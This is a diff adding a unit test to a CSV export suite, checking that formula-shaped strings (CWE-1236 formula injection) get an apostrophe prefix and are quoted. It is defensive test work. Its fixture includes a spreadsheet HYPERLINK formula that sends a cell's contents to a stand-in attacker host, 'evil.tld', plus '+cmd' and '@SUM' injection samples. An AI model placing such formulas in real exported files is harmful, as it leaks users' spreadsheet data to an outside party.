@@ -80,6 +80,23 @@ describe('toCsv (RFC-4180)', () => {
     expect(csv.charCodeAt(0)).toBe(0xfeff);
     expect(csv.slice(1)).toBe(['a,"b,c"', 'plain,"has,comma"', '"say ""hi""","line1\nline2"', ',3'].join('\r\n'));
   });
+  it('neutralises formula-shaped strings (CWE-1236) and leaves numbers alone', () => {
+    const csv = toCsv(['msg', 'n'], [
+      ['=HYPERLINK("http://evil.tld/leak?x="&A1,"open")', -3],
+      ['+cmd', 1],
+      ['-1 fewer', 2],
+      ['@SUM(A1)', 3],
+      ['\tlead tab', 4],
+      ["it's fine", 5],
+    ]).slice(1).split('\r\n');
+    expect(csv[1]).toBe('"\'=HYPERLINK(""http://evil.tld/leak?x=""&A1,""open"")",-3');
+    expect(csv[2]).toBe('"\'+cmd",1');
+    expect(csv[3]).toBe('"\'-1 fewer",2');
+    expect(csv[4]).toBe('"\'@SUM(A1)",3');
+    expect(csv[5]).toBe('"\'\tlead tab",4');
+    // an apostrophe inside a normal string is quoted, not prefixed
+    expect(csv[6]).toBe('"it\'s fine",5');
+  });
   it('round trips a catalogue table', () => {
     const { columns, rows } = flattenWidgetData('table', WIDGET_CATALOG.table.example as unknown as Record<string, unknown>);
     expect(toCsv(columns, rows).split('\r\n')).toHaveLength(3);
